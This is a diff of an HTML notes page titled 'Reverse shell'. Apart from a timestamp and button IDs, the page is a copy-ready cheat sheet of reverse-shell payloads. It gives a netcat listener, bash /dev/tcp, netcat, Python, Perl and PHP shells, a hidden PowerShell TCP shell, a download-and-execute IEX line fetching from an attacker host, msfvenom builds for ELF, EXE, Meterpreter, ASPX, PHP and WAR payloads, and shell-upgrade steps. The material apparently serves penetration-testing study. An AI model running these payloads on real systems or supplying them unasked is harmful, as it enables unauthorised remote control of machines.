@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-12-02 Wed 21:44 -->
+<!-- 2026-12-07 Mon 09:53 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Reverse shell</title>
@@ -903,11 +903,11 @@ Related: <a href="20260314T005725--webshell__concept_cybersecurity.html">Webshel
 <h2 id="orgbb41b4e">1. Listener — Always Start First</h2>
 <div class="outline-text-2" id="text-orgbb41b4e">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_36903e98165d4395b7ebdfab8d9f1da3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f2a5ba8466aa4f429cdd621af0c17c14>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_36903e98165d4395b7ebdfab8d9f1da3=document.querySelector('button[name=btn_36903e98165d4395b7ebdfab8d9f1da3]');
-copyBtnbtn_36903e98165d4395b7ebdfab8d9f1da3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Basic netcat listener\nnc -lvnp 4444\n\n# rlwrap for arrow keys and history (recommended)\nrlwrap nc -lvnp 4444\n`);copyBtnbtn_36903e98165d4395b7ebdfab8d9f1da3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_36903e98165d4395b7ebdfab8d9f1da3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_f2a5ba8466aa4f429cdd621af0c17c14=document.querySelector('button[name=btn_f2a5ba8466aa4f429cdd621af0c17c14]');
+copyBtnbtn_f2a5ba8466aa4f429cdd621af0c17c14.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Basic netcat listener\nnc -lvnp 4444\n\n# rlwrap for arrow keys and history (recommended)\nrlwrap nc -lvnp 4444\n`);copyBtnbtn_f2a5ba8466aa4f429cdd621af0c17c14.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f2a5ba8466aa4f429cdd621af0c17c14.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -924,11 +924,11 @@ let res = copyTextToClipboard(`# Basic netcat listener\nnc -lvnp 4444\n\n# rlwra
 <h2 id="orgc02e9a1">2. Linux Payloads</h2>
 <div class="outline-text-2" id="text-orgc02e9a1">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_6a8c5c57a6434c03ac20689d37a3f66e>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_5e75a6a7d3824cfca32870248fbec636>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_6a8c5c57a6434c03ac20689d37a3f66e=document.querySelector('button[name=btn_6a8c5c57a6434c03ac20689d37a3f66e]');
-copyBtnbtn_6a8c5c57a6434c03ac20689d37a3f66e.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Bash TCP — most reliable on Linux\nbash -i >& /dev/tcp/$ATTACKER/4444 0>&1\n\n# URL-encoded (for webshell delivery via curl)\nbash+-c+'bash+-i+>%26+/dev/tcp/$ATTACKER/4444+0>%261'\n\n# Bash alternative if >& is filtered\nbash -i > /dev/tcp/$ATTACKER/4444 0<&1 2>&1\n\n# Netcat with -e (if available)\nnc -e /bin/bash $ATTACKER 4444\n\n# Netcat without -e (BusyBox / stripped nc)\nrm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc $ATTACKER 4444 > /tmp/f\n\n# Python 3\npython3 -c 'import socket,subprocess,os;\ns=socket.socket();s.connect((\"$ATTACKER\",4444));\nos.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);\nsubprocess.call([\"/bin/bash\",\"-i\"])'\n\n# Python 2\npython -c 'import socket,subprocess,os;\ns=socket.socket();s.connect((\"$ATTACKER\",4444));\nos.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);\nsubprocess.call([\"/bin/sh\",\"-i\"])'\n\n# Perl\nperl -e 'use Socket;$i=\"$ATTACKER\";$p=4444;\nsocket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));\nconnect(S,sockaddr_in($p,inet_aton($i)));\nopen(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");\nexec(\"/bin/bash -i\");'\n\n# PHP (useful directly in webshell context)\nphp -r '$sock=fsockopen(\"$ATTACKER\",4444);\nexec(\"/bin/bash -i <&3 >&3 2>&3\");'\n`);copyBtnbtn_6a8c5c57a6434c03ac20689d37a3f66e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6a8c5c57a6434c03ac20689d37a3f66e.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_5e75a6a7d3824cfca32870248fbec636=document.querySelector('button[name=btn_5e75a6a7d3824cfca32870248fbec636]');
+copyBtnbtn_5e75a6a7d3824cfca32870248fbec636.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Bash TCP — most reliable on Linux\nbash -i >& /dev/tcp/$ATTACKER/4444 0>&1\n\n# URL-encoded (for webshell delivery via curl)\nbash+-c+'bash+-i+>%26+/dev/tcp/$ATTACKER/4444+0>%261'\n\n# Bash alternative if >& is filtered\nbash -i > /dev/tcp/$ATTACKER/4444 0<&1 2>&1\n\n# Netcat with -e (if available)\nnc -e /bin/bash $ATTACKER 4444\n\n# Netcat without -e (BusyBox / stripped nc)\nrm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc $ATTACKER 4444 > /tmp/f\n\n# Python 3\npython3 -c 'import socket,subprocess,os;\ns=socket.socket();s.connect((\"$ATTACKER\",4444));\nos.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);\nsubprocess.call([\"/bin/bash\",\"-i\"])'\n\n# Python 2\npython -c 'import socket,subprocess,os;\ns=socket.socket();s.connect((\"$ATTACKER\",4444));\nos.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);\nsubprocess.call([\"/bin/sh\",\"-i\"])'\n\n# Perl\nperl -e 'use Socket;$i=\"$ATTACKER\";$p=4444;\nsocket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));\nconnect(S,sockaddr_in($p,inet_aton($i)));\nopen(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");\nexec(\"/bin/bash -i\");'\n\n# PHP (useful directly in webshell context)\nphp -r '$sock=fsockopen(\"$ATTACKER\",4444);\nexec(\"/bin/bash -i <&3 >&3 2>&3\");'\n`);copyBtnbtn_5e75a6a7d3824cfca32870248fbec636.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5e75a6a7d3824cfca32870248fbec636.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -977,11 +977,11 @@ exec("/bin/bash -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'</span>
 <h2 id="org3d9d214">3. Windows Payloads</h2>
 <div class="outline-text-2" id="text-org3d9d214">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_cff060af65d441ca8630b0eddd4e9e1f>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c7859ead40664c9a91bb2592dfd525e8>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_cff060af65d441ca8630b0eddd4e9e1f=document.querySelector('button[name=btn_cff060af65d441ca8630b0eddd4e9e1f]');
-copyBtnbtn_cff060af65d441ca8630b0eddd4e9e1f.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# PowerShell — most reliable on modern Windows\npowershell -NoP -NonI -W Hidden -Exec Bypass -c \\\n  \"$client = New-Object System.Net.Sockets.TCPClient('$ATTACKER',4444);\n  $stream = $client.GetStream();\n  [byte[]]$bytes = 0..65535|%{0};\n  while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){\n    $data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);\n    $sendback = (iex $data 2>&1 | Out-String);\n    $sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';\n    $sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);\n    $stream.Write($sendbyte,0,$sendbyte.Length);\n    $stream.Flush()};$client.Close()\"\n\n# PowerShell one-liner — download and execute hosted script\npowershell -c \"IEX(New-Object Net.WebClient).DownloadString('http://$ATTACKER/rev.ps1')\"\n\n# Invoke-PowerShellTcp.ps1 (Nishang) — host and call\n# Add to end of file: Invoke-PowerShellTcp -Reverse -IPAddress $ATTACKER -Port 4444\n\n# Netcat for Windows\n.\\nc.exe -e cmd.exe $ATTACKER 4444\n`);copyBtnbtn_cff060af65d441ca8630b0eddd4e9e1f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_cff060af65d441ca8630b0eddd4e9e1f.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c7859ead40664c9a91bb2592dfd525e8=document.querySelector('button[name=btn_c7859ead40664c9a91bb2592dfd525e8]');
+copyBtnbtn_c7859ead40664c9a91bb2592dfd525e8.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# PowerShell — most reliable on modern Windows\npowershell -NoP -NonI -W Hidden -Exec Bypass -c \\\n  \"$client = New-Object System.Net.Sockets.TCPClient('$ATTACKER',4444);\n  $stream = $client.GetStream();\n  [byte[]]$bytes = 0..65535|%{0};\n  while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){\n    $data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);\n    $sendback = (iex $data 2>&1 | Out-String);\n    $sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';\n    $sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);\n    $stream.Write($sendbyte,0,$sendbyte.Length);\n    $stream.Flush()};$client.Close()\"\n\n# PowerShell one-liner — download and execute hosted script\npowershell -c \"IEX(New-Object Net.WebClient).DownloadString('http://$ATTACKER/rev.ps1')\"\n\n# Invoke-PowerShellTcp.ps1 (Nishang) — host and call\n# Add to end of file: Invoke-PowerShellTcp -Reverse -IPAddress $ATTACKER -Port 4444\n\n# Netcat for Windows\n.\\nc.exe -e cmd.exe $ATTACKER 4444\n`);copyBtnbtn_c7859ead40664c9a91bb2592dfd525e8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c7859ead40664c9a91bb2592dfd525e8.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1014,11 +1014,11 @@ let res = copyTextToClipboard(`# PowerShell — most reliable on modern Windows\
 <h2 id="orga6355ee">4. Msfvenom Payloads</h2>
 <div class="outline-text-2" id="text-orga6355ee">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_728ae96db83947df905149bd51a59b8d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_716041e239144254ba98513186359a6a>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_728ae96db83947df905149bd51a59b8d=document.querySelector('button[name=btn_728ae96db83947df905149bd51a59b8d]');
-copyBtnbtn_728ae96db83947df905149bd51a59b8d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Linux ELF\nmsfvenom -p linux/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f elf -o shell.elf\n\n# Windows EXE\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f exe -o shell.exe\n\n# Windows Meterpreter\nmsfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=$ATTACKER LPORT=4444 -f exe -o meter.exe\n\n# ASPX (IIS)\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f aspx -o shell.aspx\n\n# PHP\nmsfvenom -p php/reverse_php LHOST=$ATTACKER LPORT=4444 -f raw -o shell.php\n\n# WAR (Tomcat)\nmsfvenom -p java/jsp_shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f war -o shell.war\n`);copyBtnbtn_728ae96db83947df905149bd51a59b8d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_728ae96db83947df905149bd51a59b8d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_716041e239144254ba98513186359a6a=document.querySelector('button[name=btn_716041e239144254ba98513186359a6a]');
+copyBtnbtn_716041e239144254ba98513186359a6a.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Linux ELF\nmsfvenom -p linux/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f elf -o shell.elf\n\n# Windows EXE\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f exe -o shell.exe\n\n# Windows Meterpreter\nmsfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=$ATTACKER LPORT=4444 -f exe -o meter.exe\n\n# ASPX (IIS)\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f aspx -o shell.aspx\n\n# PHP\nmsfvenom -p php/reverse_php LHOST=$ATTACKER LPORT=4444 -f raw -o shell.php\n\n# WAR (Tomcat)\nmsfvenom -p java/jsp_shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f war -o shell.war\n`);copyBtnbtn_716041e239144254ba98513186359a6a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_716041e239144254ba98513186359a6a.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1055,11 +1055,11 @@ Raw reverse shells have no tab completion, no arrow keys, and
 <h3 id="orgf6c6442">Python PTY (Linux — most common)</h3>
 <div class="outline-text-3" id="text-orgf6c6442">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_63ed2a3f69f7426ba42c80c58bbf80cc>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e6bd1637472143f5b523bbab7f94b4fb>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_63ed2a3f69f7426ba42c80c58bbf80cc=document.querySelector('button[name=btn_63ed2a3f69f7426ba42c80c58bbf80cc]');
-copyBtnbtn_63ed2a3f69f7426ba42c80c58bbf80cc.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# On target\npython3 -c 'import pty; pty.spawn(\"/bin/bash\")'\n# Ctrl+Z to background\nstty raw -echo; fg\n# Press Enter twice\nexport TERM=xterm\n`);copyBtnbtn_63ed2a3f69f7426ba42c80c58bbf80cc.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_63ed2a3f69f7426ba42c80c58bbf80cc.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_e6bd1637472143f5b523bbab7f94b4fb=document.querySelector('button[name=btn_e6bd1637472143f5b523bbab7f94b4fb]');
+copyBtnbtn_e6bd1637472143f5b523bbab7f94b4fb.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# On target\npython3 -c 'import pty; pty.spawn(\"/bin/bash\")'\n# Ctrl+Z to background\nstty raw -echo; fg\n# Press Enter twice\nexport TERM=xterm\n`);copyBtnbtn_e6bd1637472143f5b523bbab7f94b4fb.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e6bd1637472143f5b523bbab7f94b4fb.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1077,11 +1077,11 @@ let res = copyTextToClipboard(`# On target\npython3 -c 'import pty; pty.spawn(\"
 <h3 id="orgfeb09bb">rlwrap (before connecting)</h3>
 <div class="outline-text-3" id="text-orgfeb09bb">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_6bcff9624ee047a082cd1cf4ecfd73d8>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_2e4313dc5f9840448c95732d09d663cc>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_6bcff9624ee047a082cd1cf4ecfd73d8=document.querySelector('button[name=btn_6bcff9624ee047a082cd1cf4ecfd73d8]');
-copyBtnbtn_6bcff9624ee047a082cd1cf4ecfd73d8.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`rlwrap nc -lvnp 4444\n# Provides readline — arrows and history work without further steps\n`);copyBtnbtn_6bcff9624ee047a082cd1cf4ecfd73d8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6bcff9624ee047a082cd1cf4ecfd73d8.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_2e4313dc5f9840448c95732d09d663cc=document.querySelector('button[name=btn_2e4313dc5f9840448c95732d09d663cc]');
+copyBtnbtn_2e4313dc5f9840448c95732d09d663cc.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`rlwrap nc -lvnp 4444\n# Provides readline — arrows and history work without further steps\n`);copyBtnbtn_2e4313dc5f9840448c95732d09d663cc.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2e4313dc5f9840448c95732d09d663cc.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1095,11 +1095,11 @@ let res = copyTextToClipboard(`rlwrap nc -lvnp 4444\n# Provides readline — arr
 <h3 id="orgf34e08d">socat (full TTY — best result)</h3>
 <div class="outline-text-3" id="text-orgf34e08d">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c23e72ebbb9249e5b4691e21b6114870>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_47cf1b0c2776400ba460a725db29a052>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_c23e72ebbb9249e5b4691e21b6114870=document.querySelector('button[name=btn_c23e72ebbb9249e5b4691e21b6114870]');
-copyBtnbtn_c23e72ebbb9249e5b4691e21b6114870.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Attacker — listen\nsocat file:\`tty\`,raw,echo=0 tcp-listen:4444\n\n# Target — connect\nsocat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:$ATTACKER:4444\n`);copyBtnbtn_c23e72ebbb9249e5b4691e21b6114870.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c23e72ebbb9249e5b4691e21b6114870.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_47cf1b0c2776400ba460a725db29a052=document.querySelector('button[name=btn_47cf1b0c2776400ba460a725db29a052]');
+copyBtnbtn_47cf1b0c2776400ba460a725db29a052.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Attacker — listen\nsocat file:\`tty\`,raw,echo=0 tcp-listen:4444\n\n# Target — connect\nsocat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:$ATTACKER:4444\n`);copyBtnbtn_47cf1b0c2776400ba460a725db29a052.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_47cf1b0c2776400ba460a725db29a052.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
